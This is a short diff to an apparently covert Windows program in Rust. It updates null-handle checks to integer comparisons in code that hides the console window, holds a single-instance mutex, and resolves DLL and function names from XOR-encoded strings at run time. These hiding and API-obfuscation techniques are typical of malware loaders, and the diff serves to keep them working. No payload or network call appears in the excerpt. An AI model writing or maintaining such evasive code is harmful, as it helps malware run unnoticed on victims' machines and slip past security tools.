@@ -204,7 +204,7 @@ fn main() {
     {
         unsafe {
             let hwnd = windows_sys::Win32::System::Console::GetConsoleWindow();
-            if hwnd != std::ptr::null_mut() {
+            if hwnd != 0 {
                 windows_sys::Win32::UI::WindowsAndMessaging::ShowWindow(hwnd, 0);
             }
         }
@@ -262,7 +262,7 @@ fn acquire_mutex() -> bool {
         let wide: Vec<u16> = name.encode_utf16().chain(std::iter::once(0)).collect();
         let h = windows_sys::Win32::System::Threading::CreateMutexW(
             std::ptr::null(), 1, wide.as_ptr());
-        if h.is_null() { return false; }
+        if h == 0 { return false; }
         windows_sys::Win32::Foundation::GetLastError() != 183 // ERROR_ALREADY_EXISTS
     }
 }
@@ -276,9 +276,9 @@ fn resolve_fn(dll_enc: &[u8], name_enc: &[u8]) -> Option<usize> {
         let dll = xd(dll_enc);
         let wide: Vec<u16> = dll.encode_utf16().chain(std::iter::once(0)).collect();
         let mut h = windows_sys::Win32::System::LibraryLoader::GetModuleHandleW(wide.as_ptr());
-        if h.is_null() {
+        if h == 0 {
             h = windows_sys::Win32::System::LibraryLoader::LoadLibraryW(wide.as_ptr());
-            if h.is_null() { return None; }
+            if h == 0 { return None; }
         }
         let name = xor_decode(name_enc);
         let mut cname = name.clone();
